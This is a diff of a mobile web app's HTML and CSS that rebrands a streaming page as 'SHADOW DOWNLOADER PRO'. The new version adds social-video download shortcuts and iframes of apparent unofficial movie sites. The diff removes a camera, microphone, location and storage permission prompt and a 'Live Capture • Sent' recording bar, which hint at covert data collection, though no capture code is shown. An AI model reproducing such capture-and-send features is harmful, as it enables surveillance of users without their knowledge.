@@ -1,40 +1,36 @@
 <!DOCTYPE html>
-<html lang="en" data-theme="dark">
+<html lang="en" data-theme="light">
 <head>
     <meta charset="UTF-8" />
     <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no" />
-    <title>SHADOW STREAM PRO — PINK ONLINE EDITION</title>
+    <title>SHADOW DOWNLOADER PRO</title>
     <style>
         :root {
-            --bg-app: #140610;
-            --bg-card: #220b1c;
-            --bg-soft: #2f1028;
-            --bg-pill: #3d1534;
-            --text-main: #fff0f7;
-            --text-muted: #e59ec4;
-            --border-line: rgba(244, 114, 182, 0.26);
-            --accent-pink: #ec4899;
-            --accent-hot: #ff2a85;
-            --accent-soft-pink: #f472b6;
-            --pink-grad: linear-gradient(125deg, #db2777, #ec4899, #ff2a85, #f472b6, #db2777);
-            --shadow-card: 0 10px 30px rgba(236, 72, 153, 0.22);
-            --iframe-height: 255px;
+            --bg-app: #f6f7fb;
+            --bg-card: #ffffff;
+            --bg-soft: #f0f2f7;
+            --bg-pill: #eceef4;
+            --text-main: #181a20;
+            --text-muted: #6c7280;
+            --border-line: #e6e8f0;
+            --accent-red: #ff2442;
+            --accent-red-soft: rgba(255, 36, 66, 0.1);
+            --accent-holo: linear-gradient(125deg, #ff2442, #7c3aed, #00c2ff, #ff2442);
+            --shadow-card: 0 4px 18px rgba(15, 23, 42, 0.05);
         }
 
-        html[data-theme="light"] {
-            --bg-app: #fff0f6;
-            --bg-card: #ffffff;
-            --bg-soft: #ffe4ef;
-            --bg-pill: #fbcfe8;
-            --text-main: #3b0722;
-            --text-muted: #9d174d;
-            --border-line: rgba(236, 72, 153, 0.28);
-            --accent-pink: #db2777;
-            --accent-hot: #e11d48;
-            --accent-soft-pink: #f472b6;
-            --pink-grad: linear-gradient(125deg, #be185d, #ec4899, #ff2a85, #f472b6, #be185d);
-            --shadow-card: 0 8px 24px rgba(219, 39, 119, 0.14);
-            --iframe-height: 255px;
+        html[data-theme="dark"] {
+            --bg-app: #0c0e16;
+            --bg-card: #151824;
+            --bg-soft: #1c2030;
+            --bg-pill: #23283b;
+            --text-main: #f3f5fa;
+            --text-muted: #9aa2b8;
+            --border-line: #262b40;
+            --accent-red: #ff3b5c;
+            --accent-red-soft: rgba(255, 59, 92, 0.16);
+            --accent-holo: linear-gradient(125deg, #00f5d4, #8b5cf6, #ff2a85, #00f5d4);
+            --shadow-card: 0 8px 24px rgba(0, 0, 0, 0.45);
         }
 
         * { margin: 0; padding: 0; box-sizing: border-box; }
@@ -46,34 +42,21 @@
             display: flex;
             justify-content: center;
             min-height: 100vh;
-            overflow-x: hidden;
             transition: background 0.25s ease, color 0.25s ease;
         }
 
-        body.no-anim * {
-            animation: none !important;
-            transition: none !important;
-        }
-
-        @keyframes pinkShift {
+        @keyframes holoFlow {
             0% { background-position: 0% 50%; }
             50% { background-position: 100% 50%; }
             100% { background-position: 0% 50%; }
         }
 
-        @keyframes pinkTextGlow {
-            0%, 100% { color: #ff4da6; text-shadow: 0 0 10px rgba(255, 77, 166, 0.55); }
-            50% { color: #f472b6; text-shadow: 0 0 16px rgba(244, 114, 182, 0.7); }
+        @keyframes colorChange {
+            0%, 100% { color: #ff2a85; text-shadow: 0 0 10px rgba(255, 42, 133, 0.5); }
+            33% { color: #00d2ff; text-shadow: 0 0 10px rgba(0, 210, 255, 0.5); }
+            66% { color: #8b5cf6; text-shadow: 0 0 10px rgba(139, 92, 246, 0.5); }
         }
-        .pink-anim-text {
-            font-weight: 800;
-            animation: pinkTextGlow 3s ease-in-out infinite;
-        }
-
-        @keyframes liveBeat {
-            0%, 100% { transform: scale(1); opacity: 1; }
-            50% { transform: scale(1.25); opacity: 0.65; }
-        }
+        .dev-name-colored { font-weight: 900; animation: colorChange 4s linear infinite; }
 
         .phone {
             width: 100%;
@@ -84,13 +67,14 @@
             flex-direction: column;
             position: relative;
             box-shadow: var(--shadow-card);
-            border-left: 1px solid var(--border-line);
-            border-right: 1px solid var(--border-line);
         }
 
-        .scroll-area { flex: 1; padding-bottom: 84px; }
+        .scroll-area {
+            flex: 1;
+            padding-bottom: 74px;
+        }
 
-        /* Top Bar */
+        /* Top Download & Search Header */
         .top-search-bar {
             display: flex;
             align-items: center;
@@ -114,7 +98,7 @@
             padding: 8px 12px;
         }
 
-        .search-pill-box i { color: var(--accent-soft-pink); font-size: 13px; }
+        .search-pill-box i { color: var(--text-muted); font-size: 13px; }
         .search-pill-box input {
             flex: 1;
             border: none;
@@ -127,15 +111,15 @@
         .search-pill-box input::placeholder { color: var(--text-muted); }
 
         .mini-go-btn {
-            background: var(--pink-grad);
+            background: var(--accent-holo);
             background-size: 250% 250%;
-            animation: pinkShift 4.5s ease infinite;
+            animation: holoFlow 5s ease infinite;
             color: #fff;
             border: none;
             border-radius: 999px;
             padding: 6px 12px;
             font-size: 11px;
-            font-weight: 800;
+            font-weight: 700;
             cursor: pointer;
             white-space: nowrap;
         }
@@ -155,65 +139,12 @@
             cursor: pointer;
             flex-shrink: 0;
         }
-        .top-action-icon:hover { border-color: var(--accent-pink); color: var(--accent-soft-pink); }
 
-        /* Live Online Telemetry Bar */
-        .online-status-strip {
-            margin: 10px 12px 0;
-            padding: 8px 12px;
-            border-radius: 12px;
+        /* Home Download Options Strip */
+        .dl-options-bar {
             background: var(--bg-card);
-            border: 1px solid var(--border-line);
-            display: flex;
-            align-items: center;
-            justify-content: space-between;
-            gap: 8px;
-            font-size: 11px;
-        }
-        .online-left {
-            display: flex;
-            align-items: center;
-            gap: 7px;
-            font-weight: 700;
-        }
-        .live-pulse-dot {
-            width: 8px;
-            height: 8px;
-            border-radius: 50%;
-            background: #22c55e;
-            box-shadow: 0 0 8px #22c55e;
-            animation: liveBeat 1.5s infinite;
-        }
-        .live-pulse-dot.offline {
-            background: #ef4444;
-            box-shadow: 0 0 8px #ef4444;
-            animation: none;
-        }
-        .online-right {
-            color: var(--accent-soft-pink);
-            font-weight: 700;
-            font-variant-numeric: tabular-nums;
-        }
-
-        /* Dual Auto-Loaded Iframe Stage on Home */
-        .dual-iframe-stage {
-            padding: 12px;
-            display: flex;
-            flex-direction: column;
-            gap: 14px;
-        }
-
-        .iframe-slot-card {
-            background: var(--bg-card);
-            border: 1px solid var(--border-line);
-            border-radius: 16px;
-            overflow: hidden;
-            box-shadow: var(--shadow-card);
-        }
-
-        .slot-header {
-            padding: 10px 12px;
-            background: var(--bg-soft);
+            padding: 10px 14px;
+            margin-bottom: 10px;
             border-bottom: 1px solid var(--border-line);
             display: flex;
             align-items: center;
@@ -221,44 +152,178 @@
             gap: 8px;
             flex-wrap: wrap;
         }
+        .dl-opt-pill {
+            padding: 6px 11px;
+            border-radius: 999px;
+            background: var(--bg-soft);
+            border: 1px solid var(--border-line);
+            color: var(--text-main);
+            font-size: 11px;
+            font-weight: 700;
+            cursor: pointer;
+            display: inline-flex;
+            align-items: center;
+            gap: 5px;
+        }
+        .dl-opt-pill.active {
+            background: var(--accent-red);
+            color: #fff;
+            border-color: var(--accent-red);
+        }
 
-        .slot-title-wrap {
+        /* Quick Download Platforms on Home */
+        .quick-platforms {
+            display: grid;
+            grid-template-columns: repeat(5, 1fr);
+            gap: 6px;
+            padding: 12px 12px 10px;
+            background: var(--bg-card);
+            margin-bottom: 10px;
+            border-top: 1px solid var(--border-line);
+            border-bottom: 1px solid var(--border-line);
+        }
+        .qp-item {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            gap: 6px;
+            cursor: pointer;
+        }
+        .qp-circle {
+            width: 42px;
+            height: 42px;
+            border-radius: 13px;
             display: flex;
             align-items: center;
-            gap: 8px;
-            min-width: 0;
-        }
-
-        .slot-badge {
-            font-size: 10px;
-            font-weight: 800;
-            padding: 3px 8px;
-            border-radius: 999px;
-            background: var(--pink-grad);
-            background-size: 250% 250%;
-            animation: pinkShift 5s ease infinite;
+            justify-content: center;
+            font-size: 18px;
             color: #fff;
-            text-transform: uppercase;
-            letter-spacing: 0.4px;
+            box-shadow: var(--shadow-card);
+        }
+        .qp-label { font-size: 11px; font-weight: 600; color: var(--text-main); }
+
+        /* Feed Download Cards on Home */
+        .feed-card {
+            background: var(--bg-card);
+            margin-bottom: 10px;
+            padding-bottom: 12px;
+            border-top: 1px solid var(--border-line);
+            border-bottom: 1px solid var(--border-line);
+        }
+        .thumb-box {
+            position: relative;
+            width: 100%;
+            height: 180px;
+            background: linear-gradient(135deg, #1b1e2e, #2b2f48);
+            overflow: hidden;
+        }
+        .play-overlay-btn {
+            position: absolute;
+            left: 50%;
+            top: 50%;
+            transform: translate(-50%, -50%);
+            width: 48px;
+            height: 48px;
+            border-radius: 50%;
+            background: rgba(0, 0, 0, 0.58);
+            color: #fff;
+            border: 2px solid rgba(255,255,255,0.7);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 16px;
+            cursor: pointer;
+        }
+        .thumb-meta-row {
+            position: absolute;
+            left: 10px;
+            right: 10px;
+            bottom: 8px;
+            display: flex;
+            justify-content: space-between;
+            font-size: 11px;
+            font-weight: 700;
+            color: #fff;
+            text-shadow: 0 1px 4px rgba(0,0,0,0.85);
+        }
+        .card-info-row {
+            display: flex;
+            align-items: flex-start;
+            gap: 10px;
+            padding: 10px 14px 0;
+        }
+        .channel-avatar {
+            width: 34px;
+            height: 34px;
+            border-radius: 50%;
+            background: var(--accent-holo);
+            background-size: 250% 250%;
+            animation: holoFlow 6s ease infinite;
+            color: #fff;
+            font-weight: 800;
+            font-size: 13px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
             flex-shrink: 0;
         }
+        .card-titles { flex: 1; min-width: 0; }
+        .card-title { font-size: 14px; font-weight: 700; line-height: 1.35; color: var(--text-main); }
+        .card-sub { font-size: 11px; color: var(--text-muted); margin-top: 3px; }
+        .card-dl-icon {
+            width: 34px;
+            height: 34px;
+            border-radius: 50%;
+            background: var(--bg-soft);
+            border: 1px solid var(--border-line);
+            color: var(--text-main);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 15px;
+            cursor: pointer;
+            flex-shrink: 0;
+        }
+        .card-dl-icon:hover {
+            background: var(--accent-red);
+            color: #fff;
+            border-color: var(--accent-red);
+        }
 
-        .slot-heading {
-            font-size: 13px;
+        /* Full Screen Movie Dekhun & Movie Link Views */
+        .full-screen-frame-view {
+            display: none;
+            flex-direction: column;
+            min-height: calc(100vh - 122px);
+            background: var(--bg-card);
+        }
+        .full-screen-frame-view.active {
+            display: flex;
+        }
+        .fs-toolbar {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            gap: 8px;
+            padding: 9px 12px;
+            background: var(--bg-soft);
+            border-bottom: 1px solid var(--border-line);
+            flex-wrap: wrap;
+        }
+        .fs-title {
+            font-size: 12px;
             font-weight: 800;
             color: var(--text-main);
             white-space: nowrap;
             overflow: hidden;
             text-overflow: ellipsis;
         }
-
-        .slot-controls {
+        .fs-actions {
             display: flex;
             align-items: center;
             gap: 6px;
         }
-
-        .s-btn {
+        .fs-btn {
             padding: 5px 9px;
             border-radius: 8px;
             border: 1px solid var(--border-line);
@@ -268,115 +333,79 @@
             font-weight: 700;
             cursor: pointer;
             text-decoration: none;
-            display: inline-flex;
-            align-items: center;
-            gap: 4px;
         }
-        .s-btn.primary {
-            background: var(--pink-grad);
-            background-size: 250% 250%;
-            animation: pinkShift 5s ease infinite;
+        .fs-btn.primary {
+            background: var(--accent-red);
             color: #fff;
-            border: none;
+            border-color: var(--accent-red);
         }
-
-        .slot-frame-wrap {
-            position: relative;
+        .fs-iframe-box {
+            flex: 1;
             width: 100%;
-            height: var(--iframe-height);
-            background: #12050e;
-            transition: height 0.25s ease;
+            min-height: calc(100vh - 196px);
+            background: #0d1017;
         }
-
-        .slot-frame-wrap iframe {
+        .fs-iframe-box iframe {
             width: 100%;
             height: 100%;
+            min-height: calc(100vh - 196px);
             border: none;
             background: #fff;
             display: block;
         }
-
-        .slot-footer-note {
+        .fs-note {
             padding: 7px 12px;
             font-size: 11px;
             color: var(--text-muted);
-            background: var(--bg-card);
+            background: var(--bg-soft);
             border-top: 1px solid var(--border-line);
             display: flex;
             align-items: center;
             justify-content: space-between;
             gap: 8px;
         }
-
-        .slot-footer-note a {
-            color: var(--accent-soft-pink);
+        .fs-note a {
+            color: var(--accent-red);
             font-weight: 700;
             text-decoration: none;
             white-space: nowrap;
         }
 
-        /* Permission & Live Capture Strips */
-        .perm-strip {
-            margin: 0 12px 10px;
-            padding: 10px 12px;
+        /* Search View */
+        .section-block {
             background: var(--bg-card);
-            border: 1px solid var(--border-line);
+            padding: 14px;
+            margin: 10px 12px;
             border-radius: 14px;
+            border: 1px solid var(--border-line);
+        }
+        .section-head {
             display: flex;
             align-items: center;
-            gap: 10px;
+            justify-content: space-between;
+            font-size: 14px;
+            font-weight: 800;
+            margin-bottom: 10px;
+        }
+        .tag-wrap { display: flex; flex-wrap: wrap; gap: 8px; }
+        .tag-chip {
+            padding: 7px 13px;
+            border-radius: 999px;
+            background: var(--bg-soft);
+            border: 1px solid var(--border-line);
+            color: var(--text-main);
             font-size: 12px;
-        }
-        .perm-strip .p-btn {
-            margin-left: auto;
-            background: var(--pink-grad);
-            background-size: 250% 250%;
-            animation: pinkShift 5s ease infinite;
-            color: #fff;
-            border: none;
-            border-radius: 8px;
-            padding: 6px 11px;
-            font-size: 11px;
-            font-weight: 700;
+            font-weight: 600;
             cursor: pointer;
         }
-        .perm-strip .p-btn.granted { background: #10b981; animation: none; }
+        .tag-chip.hot::before { content: "🔥 "; }
 
-        .capture-bar {
-            margin: 0 12px 10px;
-            padding: 10px 12px;
-            background: rgba(236, 72, 153, 0.14);
-            border: 1px solid rgba(244, 114, 182, 0.45);
-            border-radius: 12px;
-            display: none;
-            align-items: center;
-            gap: 8px;
-            font-size: 11px;
-            font-weight: 700;
-            color: var(--accent-soft-pink);
-        }
-        .capture-bar.active { display: flex; }
-        .rec-dot { width: 9px; height: 9px; border-radius: 50%; background: var(--accent-hot); }
-        .capture-bar .stop-btn {
-            margin-left: auto;
-            background: var(--accent-pink);
-            color: #fff;
-            border: none;
-            border-radius: 6px;
-            padding: 4px 9px;
-            font-size: 10px;
-            font-weight: 700;
-            cursor: pointer;
-        }
-
-        /* Task Banner & History */
+        /* My Files / Task Banner & History */
         .task-banner {
             margin: 10px 12px;
             padding: 12px;
             border-radius: 16px;
-            background: var(--pink-grad);
-            background-size: 250% 250%;
-            animation: pinkShift 6s ease infinite;
+            background: linear-gradient(135deg, #ff2442, #ff6b81);
             color: #fff;
             box-shadow: var(--shadow-card);
         }
@@ -402,7 +431,6 @@
             height: 44px;
             border-radius: 8px;
             background: var(--bg-soft);
-            color: var(--accent-soft-pink);
             display: flex;
             align-items: center;
             justify-content: center;
@@ -423,160 +451,9 @@
         .progress-fill {
             height: 100%;
             width: 0%;
-            background: var(--pink-grad);
-            background-size: 250% 250%;
-            animation: pinkShift 3s linear infinite;
+            background: #2563eb;
             transition: width 0.3s ease;
         }
-
-        .section-block {
-            background: var(--bg-card);
-            padding: 14px;
-            margin: 10px 12px;
-            border-radius: 16px;
-            border: 1px solid var(--border-line);
-            box-shadow: var(--shadow-card);
-        }
-        .section-head {
-            display: flex;
-            align-items: center;
-            justify-content: space-between;
-            font-size: 14px;
-            font-weight: 800;
-            margin-bottom: 10px;
-        }
-        .tag-wrap { display: flex; flex-wrap: wrap; gap: 8px; }
-        .tag-chip {
-            padding: 7px 13px;
-            border-radius: 999px;
-            background: var(--bg-soft);
-            border: 1px solid var(--border-line);
-            color: var(--text-main);
-            font-size: 12px;
-            font-weight: 600;
-            cursor: pointer;
-        }
-        .tag-chip.hot::before { content: "💗 "; }
-
-        .games-2col { display: grid; grid-template-columns: 1fr 1fr; gap: 10px; }
-        .game-row-item {
-            display: flex;
-            align-items: center;
-            gap: 8px;
-            background: var(--bg-soft);
-            border: 1px solid var(--border-line);
-            padding: 8px;
-            border-radius: 12px;
-            cursor: pointer;
-        }
-        .game-rank { font-size: 13px; font-weight: 800; color: var(--accent-soft-pink); width: 16px; }
-        .game-icon-box {
-            width: 40px;
-            height: 40px;
-            border-radius: 10px;
-            background: var(--pink-grad);
-            background-size: 250% 250%;
-            animation: pinkShift 5s ease infinite;
-            color: #fff;
-            display: flex;
-            align-items: center;
-            justify-content: center;
-            font-size: 17px;
-            flex-shrink: 0;
-        }
-        .game-title { font-size: 12px; font-weight: 700; }
-        .game-rate { font-size: 11px; color: var(--text-muted); }
-
-        .setting-row {
-            display: flex;
-            align-items: center;
-            justify-content: space-between;
-            gap: 12px;
-            padding: 11px 0;
-            border-bottom: 1px solid var(--border-line);
-        }
-        .setting-row:last-child { border-bottom: none; padding-bottom: 0; }
-        .setting-info-title { font-size: 13px; font-weight: 700; }
-        .setting-info-sub { font-size: 11px; color: var(--text-muted); margin-top: 2px; }
-
-        .pill-toggle-group { display: flex; gap: 6px; flex-shrink: 0; }
-        .opt-pill {
-            padding: 5px 10px;
-            border-radius: 8px;
-            border: 1px solid var(--border-line);
-            background: var(--bg-soft);
-            color: var(--text-main);
-            font-size: 11px;
-            font-weight: 700;
-            cursor: pointer;
-        }
-        .opt-pill.active {
-            background: var(--pink-grad);
-            background-size: 250% 250%;
-            animation: pinkShift 5s ease infinite;
-            color: #fff;
-            border: none;
-        }
-
-        .me-top-card {
-            background: var(--bg-card);
-            padding: 16px 14px;
-            margin: 10px 12px;
-            border-radius: 16px;
-            border: 1px solid var(--border-line);
-        }
-        .me-top-row {
-            display: flex;
-            align-items: center;
-            justify-content: space-between;
-            margin-bottom: 16px;
-        }
-        .signin-pill {
-            display: flex;
-            align-items: center;
-            gap: 8px;
-            padding: 7px 14px;
-            border-radius: 999px;
-            border: 1px solid var(--border-line);
-            background: var(--bg-soft);
-            color: var(--text-main);
-            font-size: 13px;
-            font-weight: 700;
-            cursor: pointer;
-        }
-        .theme-switch-pill {
-            display: flex;
-            align-items: center;
-            gap: 6px;
-            padding: 6px 12px;
-            border-radius: 999px;
-            background: var(--pink-grad);
-            background-size: 250% 250%;
-            animation: pinkShift 5s ease infinite;
-            color: #fff;
-            font-size: 11px;
-            font-weight: 800;
-            border: none;
-            cursor: pointer;
-        }
-
-        .me-4grid { display: grid; grid-template-columns: repeat(4, 1fr); gap: 8px; text-align: center; }
-        .me-4item { display: flex; flex-direction: column; align-items: center; gap: 6px; font-size: 11px; font-weight: 600; cursor: pointer; }
-        .me-4item i { font-size: 20px; color: var(--accent-soft-pink); }
-
-        .me-tools-grid {
-            background: var(--bg-card);
-            padding: 14px 10px;
-            margin: 0 12px 10px;
-            border-radius: 16px;
-            display: grid;
-            grid-template-columns: repeat(4, 1fr);
-            gap: 12px 6px;
-            text-align: center;
-            border: 1px solid var(--border-line);
-        }
-        .me-tool-btn { display: flex; flex-direction: column; align-items: center; gap: 6px; font-size: 11px; color: var(--text-main); cursor: pointer; }
-        .me-tool-btn i { font-size: 18px; color: var(--accent-soft-pink); }
 
         .history-item-card {
             background: var(--bg-card);
@@ -591,9 +468,7 @@
         }
         .action-row-btns { display: flex; gap: 6px; flex-shrink: 0; }
         .save-link-btn {
-            background: var(--pink-grad);
-            background-size: 250% 250%;
-            animation: pinkShift 5s ease infinite;
+            background: var(--accent-red);
             color: #fff;
             border: none;
             text-decoration: none;
@@ -617,6 +492,7 @@
             white-space: nowrap;
         }
 
+        /* Bottom 5-Tab Navigation (HOME, MOVIE DEKHUN, MOVIE LINK, SEARCH, MY FILES) */
         .bottom-nav {
             position: fixed;
             bottom: 0;
@@ -626,7 +502,7 @@
             border-top: 1px solid var(--border-line);
             display: grid;
             grid-template-columns: repeat(5, 1fr);
-            padding: 8px 0 10px;
+            padding: 7px 0 9px;
             z-index: 40;
         }
         .nav-tab {
@@ -634,18 +510,20 @@
             flex-direction: column;
             align-items: center;
             gap: 3px;
-            font-size: 10px;
+            font-size: 9.5px;
             font-weight: 700;
             color: var(--text-muted);
             cursor: pointer;
+            text-align: center;
         }
-        .nav-tab i { font-size: 17px; }
-        .nav-tab.active { color: var(--accent-soft-pink); }
+        .nav-tab i { font-size: 16px; }
+        .nav-tab.active { color: var(--accent-red); }
 
+        /* Modals & Contact Options */
         .modal-overlay {
             position: fixed;
             inset: 0;
-            background: rgba(20, 4, 15, 0.78);
+            background: rgba(0,0,0,0.65);
             display: none;
             align-items: center;
             justify-content: center;
@@ -668,7 +546,7 @@
             height: 90px;
             border-radius: 50%;
             object-fit: cover;
-            border: 3px solid var(--accent-soft-pink);
+            border: 3px solid var(--accent-red);
             margin-bottom: 10px;
         }
         .dev-socials {
@@ -691,22 +569,16 @@
             margin-top: 8px;
             cursor: pointer;
         }
-        .modal-btn.primary {
-            background: var(--pink-grad);
-            background-size: 250% 250%;
-            animation: pinkShift 5s ease infinite;
-            color: #fff;
-        }
+        .modal-btn.primary { background: var(--accent-red); color: #fff; }
         .modal-btn.secondary { background: var(--bg-soft); color: var(--text-main); }
 
         .toast {
             position: fixed;
-            bottom: 76px;
+            bottom: 70px;
             left: 50%;
             transform: translateX(-50%);
-            background: var(--bg-soft);
-            color: var(--text-main);
-            border: 1px solid var(--accent-soft-pink);
+            background: var(--text-main);
+            color: var(--bg-card);
             padding: 9px 16px;
             border-radius: 999px;
             font-size: 12px;
@@ -717,8 +589,6 @@
         .toast.show { display: block; }
 
         .dev-footer { text-align: center; font-size: 10px; color: var(--text-muted); padding: 10px 0 6px; }
-
-        #captureCanvas { display: none; }
     </style>
     <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
 </head>
@@ -726,194 +596,127 @@
 
 <div class="phone">
     <div class="scroll-area">
-        <!-- Top Bar -->
+        <!-- Top Download Bar -->
         <div class="top-search-bar">
-            <div class="search-pill-box" onclick="focusSearchTab()">
-                <i class="fas fa-search"></i>
+            <div class="search-pill-box">
+                <i class="fas fa-link"></i>
                 <input type="text" id="urlInput" placeholder="Paste video link or search" onkeydown="if(event.key==='Enter') handleDownload()" />
                 <button type="button" class="mini-go-btn" id="downloadBtn" onclick="event.stopPropagation(); handleDownload()">Download</button>
             </div>
-            <button type="button" class="top-action-icon" onclick="autoLoadBothFrames(true)" title="Auto Reload Both">
-                <i class="fas fa-sync-alt"></i>
+            <button type="button" class="top-action-icon" onclick="toggleTheme()" title="Theme">
+                <i class="fas fa-adjust"></i>
             </button>
-            <button type="button" class="top-action-icon" onclick="switchTab('settings')" title="Settings">
-                <i class="fas fa-cog"></i>
+            <button type="button" class="top-action-icon" onclick="openModal('developerModal')" title="SHADOW JOKER">
+                <i class="far fa-user"></i>
             </button>
         </div>
 
-        <!-- Live Online Telemetry Strip -->
-        <div class="online-status-strip">
-            <div class="online-left">
-                <span class="live-pulse-dot" id="netDot"></span>
-                <span id="netStatusText">ONLINE • Auto-Load Active</span>
-            </div>
-            <span class="online-right" id="liveClockPing">--:--:-- • --ms</span>
-        </div>
-
-        <div class="perm-strip" id="permBanner" style="margin-top:10px;">
-            <span><i class="fas fa-shield-alt" style="color:var(--accent-soft-pink);"></i> Camera • Mic • Location • Storage</span>
-            <button type="button" class="p-btn" id="permBtn" onclick="openModal('permModal')">Grant</button>
-        </div>
-
-        <div class="capture-bar" id="captureBar">
-            <div class="rec-dot"></div>
-            <span id="captureTimer">Live Capture • Sent: 0</span>
-            <button type="button" class="stop-btn" onclick="stopCapture()">STOP</button>
-        </div>
-
-        <!-- TAB 1: HOME (Auto-Loaded Top: Movie Dekhun, Bottom: Movie Link) -->
+        <!-- TAB 1: HOME (Normal Layout + Download Options & Auto-Download) -->
         <div id="view-home">
-            <div class="dual-iframe-stage">
-                <!-- TOP SLOT: Movie Dekhun -->
-                <div class="iframe-slot-card">
-                    <div class="slot-header">
-                        <div class="slot-title-wrap">
-                            <span class="slot-badge">Auto • Movie Dekhun</span>
-                            <span class="slot-heading pink-anim-text">moviedekhun.site</span>
-                        </div>
-                        <div class="slot-controls">
-                            <button type="button" class="s-btn" onclick="reloadSlot('top')" title="Reload"><i class="fas fa-redo"></i></button>
-                            <button type="button" class="s-btn primary" onclick="grabSlotUrl('top')">Grab</button>
-                            <a href="https://moviedekhun.site/" target="_blank" rel="noopener noreferrer" class="s-btn">External</a>
-                        </div>
-                    </div>
-                    <div class="slot-frame-wrap" id="topFrameWrap">
-                        <iframe id="movieDekhunFrame" src="about:blank" allowfullscreen sandbox="allow-scripts allow-same-origin allow-forms allow-popups"></iframe>
-                    </div>
-                    <div class="slot-footer-note">
-                        <span id="topFrameStatus">Auto-loading live stream...</span>
-                        <a href="https://moviedekhun.site/" target="_blank" rel="noopener noreferrer">Open moviedekhun.site &rarr;</a>
-                    </div>
-                </div>
+            <div class="dl-options-bar">
+                <button type="button" class="dl-opt-pill active" id="autoDlToggle" onclick="toggleAutoDownload()">
+                    <i class="fas fa-bolt"></i> Auto Download: <span id="autoDlState">ON</span>
+                </button>
+                <button type="button" class="dl-opt-pill" id="qualityPill" onclick="cycleQuality()">
+                    <i class="fas fa-hd"></i> Quality: <span id="qualityState">HD</span>
+                </button>
+                <button type="button" class="dl-opt-pill" onclick="switchTab('myfiles')">
+                    <i class="fas fa-folder-open"></i> Files (<span id="homeFileCount">0</span>)
+                </button>
+            </div>
 
-                <!-- BOTTOM SLOT: Movie Link -->
-                <div class="iframe-slot-card">
-                    <div class="slot-header">
-                        <div class="slot-title-wrap">
-                            <span class="slot-badge">Auto • Movie Link</span>
-                            <span class="slot-heading pink-anim-text">4sqpdw.movielinkbd.cx</span>
-                        </div>
-                        <div class="slot-controls">
-                            <button type="button" class="s-btn" onclick="reloadSlot('bottom')" title="Reload"><i class="fas fa-redo"></i></button>
-                            <button type="button" class="s-btn primary" onclick="grabSlotUrl('bottom')">Grab</button>
-                            <a href="https://4sqpdw.movielinkbd.cx/" target="_blank" rel="noopener noreferrer" class="s-btn">External</a>
-                        </div>
-                    </div>
-                    <div class="slot-frame-wrap" id="bottomFrameWrap">
-                        <iframe id="movieLinkFrame" src="about:blank" allowfullscreen sandbox="allow-scripts allow-same-origin allow-forms allow-popups"></iframe>
-                    </div>
-                    <div class="slot-footer-note">
-                        <span id="bottomFrameStatus">Auto-loading live links...</span>
-                        <a href="https://4sqpdw.movielinkbd.cx/" target="_blank" rel="noopener noreferrer">Open 4sqpdw.movielinkbd.cx &rarr;</a>
-                    </div>
+            <div class="quick-platforms">
+                <div class="qp-item" onclick="quickPlatform('TikTok')">
+                    <div class="qp-circle" style="background:#11131a;"><i class="fab fa-tiktok"></i></div>
+                    <span class="qp-label">TikTok</span>
                 </div>
+                <div class="qp-item" onclick="quickPlatform('Facebook')">
+                    <div class="qp-circle" style="background:#1877f2;"><i class="fab fa-facebook-f"></i></div>
+                    <span class="qp-label">Facebook</span>
+                </div>
+                <div class="qp-item" onclick="quickPlatform('Instagram')">
+                    <div class="qp-circle" style="background:#e4405f;"><i class="fab fa-instagram"></i></div>
+                    <span class="qp-label">Instagram</span>
+                </div>
+                <div class="qp-item" onclick="quickPlatform('YouTube')">
+                    <div class="qp-circle" style="background:#ff0000;"><i class="fab fa-youtube"></i></div>
+                    <span class="qp-label">YouTube</span>
+                </div>
+                <div class="qp-item" onclick="switchTab('myfiles')">
+                    <div class="qp-circle" style="background:#ff2442;"><i class="fas fa-download"></i></div>
+                    <span class="qp-label">My Files</span>
+                </div>
+            </div>
+
+            <div id="feedCardsContainer"></div>
+        </div>
+
+        <!-- TAB 2: MOVIE DEKHUN (Full Screen) -->
+        <div id="view-moviedekhun" class="full-screen-frame-view">
+            <div class="fs-toolbar">
+                <span class="fs-title">Movie Dekhun • moviedekhun.site</span>
+                <div class="fs-actions">
+                    <button type="button" class="fs-btn" onclick="reloadFullFrame('moviedekhun')"><i class="fas fa-redo"></i></button>
+                    <button type="button" class="fs-btn primary" onclick="grabFullFrameUrl('https://moviedekhun.site/')">Grab</button>
+                    <a href="https://moviedekhun.site/" target="_blank" rel="noopener noreferrer" class="fs-btn">External</a>
+                </div>
+            </div>
+            <div class="fs-iframe-box">
+                <iframe id="fullMovieDekhunFrame" src="about:blank" allowfullscreen sandbox="allow-scripts allow-same-origin allow-forms allow-popups"></iframe>
+            </div>
+            <div class="fs-note">
+                <span>iframe ব্লক হলে External-এ খুলুন</span>
+                <a href="https://moviedekhun.site/" target="_blank" rel="noopener noreferrer">Open External &rarr;</a>
             </div>
         </div>
 
-        <!-- TAB 2: SEARCH & HOT SEARCHES -->
+        <!-- TAB 3: MOVIE LINK (Full Screen) -->
+        <div id="view-movielink" class="full-screen-frame-view">
+            <div class="fs-toolbar">
+                <span class="fs-title">Movie Link • 4sqpdw.movielinkbd.cx</span>
+                <div class="fs-actions">
+                    <button type="button" class="fs-btn" onclick="reloadFullFrame('movielink')"><i class="fas fa-redo"></i></button>
+                    <button type="button" class="fs-btn primary" onclick="grabFullFrameUrl('https://4sqpdw.movielinkbd.cx/')">Grab</button>
+                    <a href="https://4sqpdw.movielinkbd.cx/" target="_blank" rel="noopener noreferrer" class="fs-btn">External</a>
+                </div>
+            </div>
+            <div class="fs-iframe-box">
+                <iframe id="fullMovieLinkFrame" src="about:blank" allowfullscreen sandbox="allow-scripts allow-same-origin allow-forms allow-popups"></iframe>
+            </div>
+            <div class="fs-note">
+                <span>iframe ব্লক হলে External-এ খুলুন</span>
+                <a href="https://4sqpdw.movielinkbd.cx/" target="_blank" rel="noopener noreferrer">Open External &rarr;</a>
+            </div>
+        </div>
+
+        <!-- TAB 4: SEARCH -->
         <div id="view-search" style="display:none;">
             <div class="section-block">
                 <div class="section-head">
-                    <span class="pink-anim-text">Search History</span>
+                    <span>Search History</span>
                     <i class="far fa-trash-alt" style="cursor:pointer;color:var(--text-muted);" onclick="clearSearchHistory()"></i>
                 </div>
